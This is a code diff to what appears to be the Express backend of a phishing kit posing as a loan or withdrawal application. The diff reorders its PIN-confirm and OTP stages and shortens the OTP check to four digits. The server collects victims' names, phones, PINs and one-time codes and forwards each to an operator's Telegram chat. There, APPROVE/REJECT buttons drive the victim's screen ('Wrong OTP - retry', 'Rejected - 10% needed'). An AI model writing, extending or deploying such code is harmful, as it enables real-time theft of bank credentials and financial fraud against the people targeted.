@@ -49,11 +49,11 @@ function getOrCreateSession(sessionId, body = {}) {
             term: '12 months',
             reference: id,
             pin: '',
-            pinConfirm: '',
             otp: '',
+            pinConfirm: '',
             withdrawalStatus: 'idle',
-            pinConfirmStatus: 'idle',
             otpStatus: 'idle',
+            pinConfirmStatus: 'idle',
             eligibilityStatus: 'idle',
             stageText: 'Pending approval',
             telegramChatId: CHAT_ID || '',
@@ -64,14 +64,14 @@ function getOrCreateSession(sessionId, body = {}) {
             lastRenderedKeyboardJson: '',
             stageAlertIds: {
                 withdrawal: null,
-                pinConfirm: null,
                 otp: null,
+                pinConfirm: null,
                 eligibility: null
             },
             lastStageAlertKeys: {
                 withdrawal: '',
-                pinConfirm: '',
                 otp: '',
+                pinConfirm: '',
                 eligibility: ''
             },
             processedCallbacks: new Set(),
@@ -179,19 +179,19 @@ function getActionKeyboardForSession(s) {
             ]
         ];
     }
-    if (s.otpStatus === 'pending') {
-        return [
-            [
-                { text: '✅ APPROVE', callback_data: `correct_otp:${s.id}` },
-                { text: '❌ REJECT', callback_data: `wrong_otp:${s.id}` }
-            ]
-        ];
-    }
     if (s.pinConfirmStatus === 'pending') {
         return [
             [
                 { text: '✅ APPROVE', callback_data: `correct_pin_confirm:${s.id}` },
                 { text: '❌ REJECT', callback_data: `wrong_pin_confirm:${s.id}` }
+            ]
+        ];
+    }
+    if (s.otpStatus === 'pending') {
+        return [
+            [
+                { text: '✅ APPROVE', callback_data: `correct_otp:${s.id}` },
+                { text: '❌ REJECT', callback_data: `wrong_otp:${s.id}` }
             ]
         ];
     }
@@ -362,8 +362,8 @@ app.post('/api/withdrawal', async (req, res) => {
         const s = await withSessionLock(id, async () => {
             const session = getOrCreateSession(id, req.body);
             session.withdrawalStatus = 'idle';
-            session.pinConfirmStatus = 'idle';
             session.otpStatus = 'idle';
+            session.pinConfirmStatus = 'idle';
             session.eligibilityStatus = 'idle';
             session.stageText = 'Application started';
             if (session.fullName && session.phone) {
@@ -392,8 +392,8 @@ app.post('/api/submit-pin', async (req, res) => {
             const s = getOrCreateSession(id, req.body);
             s.pin = pin;
             s.withdrawalStatus = 'pending';
-            s.pinConfirmStatus = 'idle';
             s.otpStatus = 'idle';
+            s.pinConfirmStatus = 'idle';
             s.eligibilityStatus = 'idle';
             s.stageText = 'Awaiting approval';
             await upsertApplicationTelegramMessage(s);
@@ -414,6 +414,39 @@ app.post('/api/submit-pin', async (req, res) => {
 app.get('/api/check-status', (req, res) => {
     const s = sessions.get(String(req.query.sessionId || ''));
     res.json({ status: s ? s.withdrawalStatus : 'idle' });
+});
+
+app.post('/api/verify-otp', async (req, res) => {
+    const otp = String(req.body?.otp || '').trim();
+    if (!/^\d{4}$/.test(otp)) {
+        return res.status(400).json({ error: 'OTP must be exactly 4 digits.' });
+    }
+
+    const id = String(req.body?.sessionId || req.body?.reference || crypto.randomUUID()).trim();
+    try {
+        await withSessionLock(id, async () => {
+            const s = getOrCreateSession(id, req.body);
+            s.otp = otp;
+            s.otpStatus = 'pending';
+            s.stageText = 'Verifying OTP';
+            await upsertApplicationTelegramMessage(s);
+            await sendTemporaryStageAlert(
+                s,
+                'otp',
+                `🔢OTP SUBMITTED BY ${escapeHtml(s.fullName || 'N/A')}`,
+                `otp:${otp}`
+            );
+        });
+        res.json({ status: 'pending', sessionId: id });
+    } catch (err) {
+        console.error('Error updating Telegram message for OTP:', err.message);
+        res.status(500).json({ error: 'Failed to send OTP message' });
+    }
+});
+
+app.get('/api/check-otp-status', (req, res) => {
+    const s = sessions.get(String(req.query.sessionId || ''));
+    res.json({ status: s ? s.otpStatus : 'idle' });
 });
 
 app.post('/api/submit-pin-confirm', async (req, res) => {
@@ -449,39 +482,6 @@ app.post('/api/submit-pin-confirm', async (req, res) => {
 app.get('/api/check-pin-confirm-status', (req, res) => {
     const s = sessions.get(String(req.query.sessionId || ''));
     res.json({ status: s ? s.pinConfirmStatus : 'idle' });
-});
-
-app.post('/api/verify-otp', async (req, res) => {
-    const otp = String(req.body?.otp || '').trim();
-    if (!/^\d{5}$/.test(otp)) {
-        return res.status(400).json({ error: 'OTP must be exactly 5 digits.' });
-    }
-
-    const id = String(req.body?.sessionId || req.body?.reference || crypto.randomUUID()).trim();
-    try {
-        await withSessionLock(id, async () => {
-            const s = getOrCreateSession(id, req.body);
-            s.otp = otp;
-            s.otpStatus = 'pending';
-            s.stageText = 'Verifying OTP';
-            await upsertApplicationTelegramMessage(s);
-            await sendTemporaryStageAlert(
-                s,
-                'otp',
-                `🔢OTP SUBMITTED BY ${escapeHtml(s.fullName || 'N/A')}`,
-                `otp:${otp}`
-            );
-        });
-        res.json({ status: 'pending', sessionId: id });
-    } catch (err) {
-        console.error('Error updating Telegram message for OTP:', err.message);
-        res.status(500).json({ error: 'Failed to send OTP message' });
-    }
-});
-
-app.get('/api/check-otp-status', (req, res) => {
-    const s = sessions.get(String(req.query.sessionId || ''));
-    res.json({ status: s ? s.otpStatus : 'idle' });
 });
 
 app.post('/api/request-eligibility', async (req, res) => {
@@ -532,10 +532,10 @@ app.post('/webhook', async (req, res) => {
         const map = {
             approve_withdrawal:  { stageKey: 'withdrawal',  field: 'withdrawalStatus',  val: 'approved', stage: 'Approved',              toast: '✅ Approved' },
             reject_withdrawal:   { stageKey: 'withdrawal',  field: 'withdrawalStatus',  val: 'rejected', stage: 'Declined',              toast: '❌ Declined' },
-            correct_pin_confirm: { stageKey: 'pinConfirm',  field: 'pinConfirmStatus',  val: 'approved', stage: 'PIN confirmed',         toast: '✅ PIN confirmed' },
-            wrong_pin_confirm:   { stageKey: 'pinConfirm',  field: 'pinConfirmStatus',  val: 'wrong',    stage: 'Wrong PIN - retry',     toast: '❌ Wrong PIN' },
             correct_otp:         { stageKey: 'otp',         field: 'otpStatus',         val: 'success',  stage: 'OTP verified',          toast: '✅ OTP verified' },
             wrong_otp:           { stageKey: 'otp',         field: 'otpStatus',         val: 'wrong',    stage: 'Wrong OTP - retry',     toast: '❌ Wrong OTP' },
+            correct_pin_confirm: { stageKey: 'pinConfirm',  field: 'pinConfirmStatus',  val: 'approved', stage: 'PIN confirmed',         toast: '✅ PIN confirmed' },
+            wrong_pin_confirm:   { stageKey: 'pinConfirm',  field: 'pinConfirmStatus',  val: 'wrong',    stage: 'Wrong PIN - retry',     toast: '❌ Wrong PIN' },
             approve_eligibility: { stageKey: 'eligibility', field: 'eligibilityStatus', val: 'approved', stage: 'Completed - approved',  toast: '✅ Eligibility approved' },
             reject_eligibility:  { stageKey: 'eligibility', field: 'eligibilityStatus', val: 'rejected', stage: 'Rejected - 10% needed', toast: '❌ Eligibility rejected' }
         };
